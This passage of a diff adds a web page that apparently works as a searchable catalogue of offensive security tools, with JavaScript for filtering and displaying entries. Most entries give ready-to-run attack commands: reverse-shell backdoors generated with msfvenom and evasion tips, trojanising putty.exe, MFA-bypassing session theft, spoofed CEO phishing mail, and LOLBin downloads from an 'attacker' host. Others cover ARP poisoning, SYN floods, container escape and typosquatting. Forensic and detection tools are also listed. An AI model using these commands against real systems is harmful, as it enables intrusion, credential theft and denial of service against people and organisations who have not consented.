+  {c:"sniff",n:"Bettercap",d:"Modern all-in-one MitM and network attack framework",k:"bettercap -iface eth0\n> net.probe on\n> arp.spoof on\n> net.sniff on\n> http.proxy on\n> https.proxy on\n# Web UI:\nbettercap -iface eth0 -eval 'api.rest on'",t:"Web UI at localhost:8083; supports HTTP/S proxying and injection"},
+  {c:"sniff",n:"Responder",d:"NBT-NS/LLMNR poisoner for LAN credential harvesting",k:"responder -I eth0 -rdwv\nresponder -I eth0 -A  # analyze mode only\nresponder -I eth0 -wrf",t:"Captures NTLMv2 hashes; then crack with hashcat -m 5600"},
+  {c:"sniff",n:"Dsniff",d:"Network sniffing suite for plaintext protocol credentials",k:"dsniff -i eth0\nurlsnarf -i eth0\nmailsnarf -i eth0\nmsgsnarf -i eth0",t:"Targets FTP, Telnet, POP3, IMAP, HTTP Basic Auth"},
+  {c:"sniff",n:"Sslstrip",d:"Downgrade HTTPS to HTTP for credential interception",k:"sslstrip -l 8080\n# Also need iptables redirect:\niptables -t nat -A PREROUTING -p tcp --destination-port 80 -j REDIRECT --to-port 8080",t:"Less effective with HSTS/HPKP; pair with ARP poisoning"},
+  {c:"social",n:"SET",d:"Full social engineering automation toolkit",k:"setoolkit\n# Spear-phishing with payload:\n1 > 1 > 2 > 14 (Adobe PDF) > 2 (meterpreter)\n# Credential harvester:\n1 > 2 > 3 > enter target URL",t:"Most comprehensive SE tool; great for generating payloads in docs"},
+  {c:"social",n:"GoPhish",d:"Open-source phishing campaign management with dashboard",k:"./gophish\n# Web UI: https://localhost:3333\n# Setup: Sending Profile > Email Template > Landing Page > Campaign",t:"Tracks email opens, link clicks, credential submissions by target"},
+  {c:"social",n:"Evilginx2",d:"2FA-bypassing reverse proxy phishing framework",k:"./evilginx2\n> phishlets hostname o365 login.microsoftonline.com\n> phishlets enable o365\n> lures create o365\n> lures get-url 0",t:"Steals session cookies — completely bypasses MFA/2FA"},
+  {c:"social",n:"King Phisher",d:"Phishing campaign toolkit with plugin support",k:"# Server: sudo kingphisher-server\n# Client GUI: kingphisher\n# Also supports SMS (smishing) via plugins",t:"Tracks campaign metrics; supports 2FA bypass similar to Evilginx"},
+  {c:"social",n:"Zphisher",d:"Automated phishing pages for 30+ popular platforms",k:"bash zphisher.sh\n# Choose from: Facebook, Gmail, Instagram, etc.\n# Supports ngrok/localxpose for public URLs",t:"Pre-built templates; use with port forwarding for external targets"},
+  {c:"social",n:"Modlishka",d:"Real-time reverse proxy for phishing with session capture",k:"./modlishka -config config.json\n# config.json: set target, phishing domain, cert",t:"Proxies real site; captures credentials AND session tokens"},
+  {c:"social",n:"EvilURL",d:"Generate Unicode homograph lookalike phishing URLs",k:"python3 evilurl.py --domain paypal.com\npython3 evilurl.py --domain google.com --list",t:"Creates visually identical URLs using Unicode Punycode characters"},
+  {c:"social",n:"Caller ID Spoofing",d:"Voice phishing (vishing) with spoofed caller ID",k:"# Via Twilio API:\ncurl -X POST 'https://api.twilio.com/2010-04-01/Accounts/SID/Calls.json' \\\n  -d 'To=+1555...' -d 'From=+1555...' -d 'Url=http://attacker/twiml.xml'",t:"Use for authorized vishing simulations; always have written authorization"},
+  {c:"malware",n:"msfvenom",d:"Generate cross-platform backdoors and RAT payloads",k:"# Windows EXE:\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f exe > rat.exe\n# Android APK:\nmsfvenom -p android/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 R > payload.apk\n# Macro for Office:\nmsfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f vba > macro.vba",t:"Encode multiple iterations with shikata_ga_nai to evade AV"},
+  {c:"malware",n:"Veil Framework",d:"Antivirus-evasion payload generator",k:"./Veil.py\n# Choose: Evasion\n# List payloads: list\n# Select: python/meterpreter/rev_tcp\n# Set LHOST / LPORT > generate",t:"Generates Python/C/PowerShell payloads that evade signature-based AV"},
+  {c:"malware",n:"TheFatRat",d:"Automated backdoor generator with built-in AV bypass",k:"./fatrat\n# Menu-driven interface\n# Pick: platform, payload type, evasion method",t:"Wraps msfvenom with automated encoding and evasion"},
+  {c:"malware",n:"Shellter",d:"Dynamic PE backdooring tool — inject into legit apps",k:"shellter\n# Auto mode: choose a legit 32-bit .exe (e.g. putty.exe)\n# Select payload: meterpreter reverse TCP\n# Output: backdoored putty.exe looks/runs legit",t:"Injects shellcode into legitimate PE files; bypasses many AV solutions"},
+  {c:"malware",n:"Pupy RAT",d:"Open-source cross-platform RAT with encrypted communications",k:"python3 pupysh.py\n> gen -S -o agent.exe windows/x64/meterpreter/reverse_tcp\n> gen -f client -S -o agent.elf linux/x64/meterpreter",t:"All comms AES-encrypted; in-memory execution; supports many platforms"},
+  {c:"malware",n:"Empire Stagers",d:"Generate fileless stagers — no file written to disk",k:"(Empire) > usestager windows/launcher_bat\n(Empire) > set Listener myListener\n(Empire) > generate\n# Also: launcher_vbs, launcher_hta, macro",t:"Stagers download and execute agent entirely in memory"},
+  {c:"phish",n:"GoPhish",d:"Best open-source phishing campaign management platform",k:"./gophish\n# 1. Create Sending Profile (SMTP server)\n# 2. Create Email Template (with tracking pixel)\n# 3. Create Landing Page (clone target site)\n# 4. Create Campaign: targets + template + landing page",t:"Dashboard shows opens, clicks, creds per target user in real time"},
+  {c:"phish",n:"Evilginx2",d:"MitM phishing framework that steals session cookies",k:"./evilginx2\n> phishlets hostname o365 login.microsoftonline.com\n> phishlets enable o365\n> lures create o365\n> lures get-url 0",t:"Captures session tokens — victim can have MFA and still be compromised"},
+  {c:"phish",n:"Swaks",d:"Swiss Army Knife SMTP — send crafted/spoofed emails",k:"swaks --to victim@target.com --from ceo@target.com \\\n  --server mail.target.com \\\n  --header 'Subject: Urgent Action Required' \\\n  --body 'Click here: http://attacker.com' \\\n  --attach 'payload.pdf'",t:"Test SPF, DKIM, DMARC controls; great for email pentest"},
+  {c:"phish",n:"Phishery",d:"Embed Basic Auth phishing prompts in Word documents",k:"./phishery -s https://attacker.com/collect \\\n  -i document_template.docx \\\n  -o phishing_doc.docx",t:"When victim opens doc, Windows Basic Auth popup appears"},
+  {c:"phish",n:"MailSniper",d:"PowerShell email harvesting and password spraying",k:"Invoke-PasswordSprayOWA -ExchHostname mail.target.com -UserList users.txt -Password Winter2024!\nInvoke-SelfSearch -Mailbox victim@target.com -SearchTerms 'password','vpn','credentials'",t:"Also extracts emails and attachments from Exchange/O365"},
+  {c:"phish",n:"Zphisher",d:"Pre-built phishing templates for 30+ platforms",k:"bash zphisher.sh\n# Platforms: Facebook, Gmail, LinkedIn, Netflix, etc.\n# Tunneling: ngrok or localxpose for public access",t:"Fast to deploy; combine with URL shorteners for final link"},
+  {c:"ransom",n:"Cuckoo Sandbox",d:"Automated behavioral malware analysis environment",k:"cuckoo submit suspicious.exe\ncuckoo submit --url http://malicious-site.com\n# Web report: http://localhost:8080",t:"Monitors file changes, registry, network, process spawning"},
+  {c:"ransom",n:"YARA",d:"Write malware detection rules based on patterns",k:"yara -r rules/ sample.exe\n# Write a rule:\nrule RansomwareSample {\n  strings:\n    $enc = 'AES-256'\n    $note = 'Your files are encrypted'\n  condition: $enc and $note\n}",t:"YARA rules are the foundation of malware detection; learn to write them"},
+  {c:"ransom",n:"Volatility",d:"Memory forensics to extract ransomware artifacts",k:"volatility -f memory.raw imageinfo\nvolatility -f memory.raw --profile=Win10x64 pstree\nvolatility -f memory.raw --profile=Win10x64 malfind\nvolatility -f memory.raw --profile=Win10x64 netscan",t:"Identify injected processes and C2 network connections from RAM"},
+  {c:"ransom",n:"ID Ransomware",d:"Identify ransomware family from sample or ransom note",k:"# Upload ransom note or encrypted file to:\n# https://id-ransomware.malwarehunterteam.com",t:"Links to public decryptors when available for the identified family"},
+  {c:"ransom",n:"RanSim",d:"Safe ransomware behavior simulator for testing defenses",k:"# KnowBe4 RanSim\n# Simulates 24 ransomware scenarios without actual damage",t:"Test endpoint protection; verify backup strategies work"},
+  {c:"spyware",n:"Meterpreter Keylogger",d:"Built-in keylogger via active Meterpreter session",k:"# In meterpreter session:\nkeyscan_start\n# ... wait for victim activity ...\nkeyscan_dump\nkeyscan_stop",t:"Captures keystrokes live from compromised system"},
+  {c:"spyware",n:"PyKeylogger",d:"Python-based keylogger with email exfiltration",k:"# Example minimal keylogger:\npip install pynput\n# See github for full pyKeylogger with email support",t:"Study for detection — check startup registry, running processes, scheduled tasks"},
+  {c:"spyware",n:"Cuckoo Sandbox",d:"Analyze spyware behavior in an isolated environment",k:"cuckoo submit spyware_sample.exe\n# Analyze: network beaconing, file writes, registry persistence",t:"Best open-source option for behavioral spyware analysis"},
+  {c:"spyware",n:"Remcos (detection focus)",d:"Commercial RAT commonly weaponized as spyware",k:"# Detect via network:\nwireshark > filter: tcp.port==4782\n# Registry check:\nreg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",t:"Look for encrypted C2 traffic and DLL injection into explorer.exe"},
+  {c:"spyware",n:"DarkComet (analysis)",d:"Legacy RAT — widely studied for AV rule development",k:"# Analyze: listen on port 1604 in Wireshark\n# Registry: HKLM\\SOFTWARE\\DC3_FABER",t:"Classic case study; good for learning IOC development"},
+  {c:"adv",n:"CALDERA",d:"Automated adversary emulation based on MITRE ATT&CK",k:"./caldera.py --insecure\n# Web UI: http://localhost:8888\n# Select adversary > deploy agents > run operation",t:"Simulate full attack chains mapped to ATT&CK techniques"},
+  {c:"adv",n:"LOLBins / LOLBas",d:"Abuse built-in OS tools to bypass AV detection",k:"# Windows download:\ncertutil.exe -urlcache -split -f http://attacker/shell.exe\n# Script execution:\nregsvr32 /s /n /u /i:http://attacker/file.sct scrobj.dll\npowershell -enc [base64_encoded_command]\n# Port scan without tools:\n1..1024 | %{$t=New-Object Net.Sockets.TcpClient; $t.Connect('192.168.1.1',$_)}",t:"Reference: lolbas-project.github.io — full list of signed MS binaries"},
+  {c:"adv",n:"DeepExploit",d:"Machine learning-powered automatic exploitation",k:"python3 deep_exploit.py -t 192.168.1.1",t:"Uses ML to select best exploit for identified services"},
+  {c:"adv",n:"Container Escape",d:"Techniques to break out of Docker/Kubernetes containers",k:"# Check for privileged container:\ncat /proc/self/status | grep CapEff\n# Mount host filesystem:\nmount /dev/sda1 /mnt/host\n# nsenter from privileged container:\nnsenter -t 1 -m -u -n -i sh",t:"Test: docker run --privileged; check for docker.sock mounted inside container"},
+  {c:"adv",n:"Binwalk / Firmware Analysis",d:"Extract and reverse-engineer IoT and router firmware",k:"binwalk -e firmware.bin\nbinwalk -A firmware.bin  # architecture scan\nstrings firmware.bin | grep -i 'pass\\|admin\\|secret'\n# Then: Ghidra or radare2 for deeper analysis",t:"Find hardcoded credentials, backdoors, and vulnerable libraries"},
+  {c:"adv",n:"Supply Chain Simulation",d:"Test and understand software supply chain attack vectors",k:"# Simulate typosquatting:\nnpm publish --access public  # publish 'lodash-util' vs 'lodash'\n# pip dependency confusion:\n# publish internal pkg name to public PyPI with higher version",t:"Based on SolarWinds, XZ Utils (CVE-2024-3094), and npm attack patterns"},
+  {c:"infra",n:"Hping3",d:"Advanced TCP/IP packet crafter for DoS, spoofing, firewalk",k:"# SYN flood:\nhping3 -S --flood -V -p 80 192.168.1.1\n# Spoof source IP:\nhping3 -a 1.2.3.4 -S -p 80 192.168.1.1\n# Firewalk:\nhping3 -S -p 80 192.168.1.1 -TTL 5",t:"Only use DoS attacks against systems you own; use for firewall testing"},
+  {c:"infra",n:"Scapy",d:"Python library for crafting and sending custom packets",k:"from scapy.all import *\n# SYN scan:\npkt = IP(dst='192.168.1.1')/TCP(dport=80,flags='S')\nresp = sr1(pkt, timeout=1)\n# ARP poison:\npkt = ARP(op=2, pdst='192.168.1.5', psrc='192.168.1.1')\nsend(pkt, loop=1)",t:"Extremely flexible; build any custom packet for any test"},
+  {c:"infra",n:"Yersinia",d:"Layer 2 attacks — VLAN hopping, STP manipulation, DHCP",k:"yersinia -G\n# CLI VLAN hop:\nyersinia dtp -attack 1\n# DHCP starvation:\nyersinia dhcp -attack 1\n# STP root:\nyersinia stp -attack 4",t:"Switch spoofing + double-tag VLAN hopping; needs physical/LAN access"},
+  {c:"infra",n:"THC-IPv6",d:"IPv6 attack toolkit for enumeration and flooding",k:"alive6 eth0\nflood_router6 eth0\nfake_router6 eth0\nredir6 eth0 victimIP fakegatewayIP",t:"Most enterprise networks poorly secure IPv6; default-enabled on Windows"},
+  {c:"infra",n:"DNSChef",d:"DNS proxy and spoofer for MitM traffic redirection",k:"dnschef --fakeip 10.10.10.1 --fakedomains targetsite.com -i eth0\ndnschef --fakeip 10.10.10.1 -i eth0  # spoof all domains",t:"Redirect any domain to your server; pair with ARP poisoning"},
+  {c:"infra",n:"GoldenEye",d:"HTTP-layer denial-of-service stress testing tool",k:"python3 goldeneye.py http://192.168.1.1 -w 500 -s 500",t:"Only use on systems you own or have explicit written authorization"},
+  {c:"infra",n:"Ostinato",d:"GUI-based packet traffic generator and analyzer",k:"# Launch Ostinato GUI\n# Define streams, set rates, transmit",t:"Useful for testing network device performance and firewall rules"},
+  {c:"forensic",n:"Autopsy",d:"GUI digital forensics platform for disk image analysis",k:"autopsy\n# Web UI: http://localhost:9999/autopsy\n# Add data source > run ingest modules > analyze timeline",t:"Timeline analysis, file recovery, keyword search, email extraction"},
+  {c:"forensic",n:"Volatility",d:"Industry-standard memory forensics framework",k:"volatility -f memory.raw imageinfo\nvolatility -f memory.raw --profile=Win10x64 pslist\nvolatility -f memory.raw --profile=Win10x64 netscan\nvolatility -f memory.raw --profile=Win10x64 hashdump\nvolatility3 -f memory.raw windows.pstree",t:"Volatility 3 (vol3) is the newer version; both are on Kali"},
+  {c:"forensic",n:"Exiftool",d:"Read and write metadata from any file format",k:"exiftool photo.jpg\nexiftool -GPS:all= -overwrite_original photo.jpg  # strip GPS\nexiftool -Author='John' -r /directory/",t:"Supports 100+ file formats; use -r for recursive processing"},
+  {c:"forensic",n:"Ghidra",d:"NSA open-source reverse engineering and disassembly suite",k:"ghidra\n# File > New Project > Import binary\n# Auto-analyze > use decompiler window\n# Functions > find main() > trace execution",t:"Free IDA Pro alternative; outputs C-like pseudocode from assembly"},
+  {c:"forensic",n:"OSINT Framework",d:"Web directory of OSINT tools organized by category",k:"# Navigate to: https://osintframework.com\n# Click categories to find the right tool",t:"Visual mind-map of OSINT sources by target type"},
+  {c:"forensic",n:"Maltego CE",d:"Visual link analysis for OSINT investigations",k:"maltego\n# Transform: domain > emails, IPs, social accounts\n# Transform: IP > geolocation, ASN, reverse DNS",t:"Community Edition is free; commercial version has more transforms"},
+  {c:"forensic",n:"Binwalk",d:"Firmware analysis — find and extract embedded files",k:"binwalk firmware.bin\nbinwalk -e firmware.bin\nbinwalk -M firmware.bin  # recursive extraction",t:"Find embedded filesystems, compressed archives, crypto constants"},
+  {c:"misc",n:"Proxychains",d:"Route tool traffic through SOCKS/HTTP proxies or Tor",k:"proxychains nmap -sT 192.168.1.1\n# Config: /etc/proxychains4.conf\n# Add Tor: socks5 127.0.0.1 9050\nproxychains firefox",t:"Requires Tor service running: service tor start"},
+  {c:"misc",n:"MITRE ATT&CK Navigator",d:"Visualize and map attack techniques to ATT&CK framework",k:"# Web: https://mitre-attack.github.io/attack-navigator\n# Create layer > select techniques > color by status",t:"Use for planning red team engagements and reporting findings"},
+  {c:"misc",n:"CyberChef",d:"Data encoding, decoding and transformation workbench",k:"# Web: https://gchq.github.io/CyberChef\n# Recipes: From Base64 > Gunzip > JSON Beautify\n# Decode JWT, extract strings, XOR, hash anything",t:"Invaluable for CTF and real-world data analysis; save recipes"},
+  {c:"misc",n:"Tmux",d:"Terminal multiplexer for organized multi-pane sessions",k:"tmux new -s pentest\n# Vertical split: Ctrl+b %\n# Horizontal split: Ctrl+b \"\n# New window: Ctrl+b c\n# Switch window: Ctrl+b [0-9]",t:"Keep Nmap, Metasploit, Burp logs open simultaneously"},
+  {c:"misc",n:"Docker (Lab Isolation)",d:"Run vulnerable apps in isolated containers for practice",k:"docker run -d -p 8080:80 webgoat/webgoat-8.0\ndocker run -d -p 8081:80 vulnerables/web-dvwa\ndocker run -d -p 3000:3000 bkimminich/juice-shop",t:"Practice on DVWA, WebGoat, OWASP Juice Shop safely"},
+  {c:"misc",n:"Kali Meta-packages",d:"Install tool categories in bulk on Kali Linux",k:"apt install kali-tools-top10\napt install kali-tools-web\napt install kali-tools-wireless\napt install kali-tools-exploitation\napt install kali-tools-forensics",t:"apt-cache search kali-tools to see all available meta-packages"},
+  {c:"misc",n:"Obsidian (Notes)",d:"Markdown knowledge base for organized pentest documentation",k:"# Download from obsidian.md\n# Create vault, link findings\n# Useful plugins: Kanban, Dataview, Templater",t:"Build a personal pentest methodology wiki; great for reports"},
+  {c:"misc",n:"BurpSuite Pro (Extensions)",d:"Extend Burp with community and professional plugins",k:"# BApp Store: ActiveScan++, Logger++, Autorize\n# Turbo Intruder for high-speed fuzzing\n# J2EEScan for Java-specific vulnerabilities",t:"Community edition free; Pro needed for scanner and some extensions"},
+];
+
+let af='all', sq='';
+function cm(id){return C.find(x=>x.id===id)||{l:id,c:'#888',b:'#222',i:'?'}}
+
+function hl(s,q){
+  if(!q)return s;
+  const e=q.replace(/[.*+?^${}()|[\]\\]/g,'\\$&');
+  return s.replace(new RegExp('('+e+')','gi'),'<mark>$1</mark>');
+}
+
+function render(){
+  const q=sq.toLowerCase();
+  const grid=document.getElementById('grid');
+  const nr=document.getElementById('nr');
+  grid.innerHTML='';
+  let tot=0;
+  C.forEach(cat=>{
+    if(af!=='all'&&af!==cat.id)return;
+    const tools=T.filter(t=>{
+      if(t.c!==cat.id)return false;
+      if(!q)return true;
+      return t.n.toLowerCase().includes(q)||t.d.toLowerCase().includes(q)||t.k.toLowerCase().includes(q)||t.t.toLowerCase().includes(q);
+    });
+    if(!tools.length)return;
+    tot+=tools.length;
+    const card=document.createElement('div');
+    card.className='card';
+    var rows='';
+    tools.forEach(function(t){rows+='<div class="tr" data-n="'+t.n.replace(/"/g,'&quot;')+'" data-c="'+t.c+'"><div class="tn">'+hl(t.n,q)+'</div><div class="td">'+hl(t.d,q)+'</div></div>';});
+    card.innerHTML='<div class="ch"><div class="ci" style="background:'+cat.b+'">'+cat.i+'</div><div class="ct">'+cat.l+'</div><div class="cc">'+tools.length+'</div></div><div class="tlist">'+rows+'</div>';
+    grid.appendChild(card);
+  });
+  nr.style.display=tot?'none':'block';
+  document.querySelectorAll('.tr').forEach(r=>r.addEventListener('click',()=>openM(r.dataset.n,r.dataset.c)));
+  document.getElementById('st').innerHTML='<div class="stat"><div class="sn">'+T.length+'</div><div class="sl">Total tools</div></div><div class="stat"><div class="sn">'+C.length+'</div><div class="sl">Categories</div></div><div class="stat"><div class="sn">'+tot+'</div><div class="sl">Showing now</div></div>';
+}
+
+function buildPills(){
+  const p=document.getElementById('pills');
+  const a=document.createElement('span');
+  a.className='pill on';a.textContent='All Categories';a.dataset.id='all';p.appendChild(a);
+  C.forEach(cat=>{
+    const x=document.createElement('span');
+    x.className='pill';x.textContent=cat.i+' '+cat.l;x.dataset.id=cat.id;p.appendChild(x);
+  });
+  p.addEventListener('click',e=>{
+    const x=e.target.closest('.pill');if(!x)return;
+    af=x.dataset.id;
+    document.querySelectorAll('.pill').forEach(p=>p.classList.remove('on'));
+    x.classList.add('on');render();
+  });
+}
+
+function openM(name,cid){
+  const t=T.find(x=>x.n===name&&x.c===cid);
+  if(!t)return;
+  const cat=cm(cid);
+  document.getElementById('mt').textContent=t.n;
+  document.getElementById('mc2').innerHTML='<span class="badge" style="background:'+cat.b+';color:#e0e0e0;border:1px solid #374151">'+cat.i+' '+cat.l+'</span>';
+  document.getElementById('md').textContent=t.d;
+  document.getElementById('mk').textContent=t.k;
+  document.getElementById('mn').textContent=t.t;
+  document.getElementById('ov').classList.add('open');
+}
+
+document.getElementById('mclose').onclick=()=>document.getElementById('ov').classList.remove('open');
+document.getElementById('ov').onclick=e=>{if(e.target===e.currentTarget)e.currentTarget.classList.remove('open')};
+document.getElementById('sq').oninput=e=>{sq=e.target.value;render()};
+buildPills();render();
+</script>
+</body>
+</html>
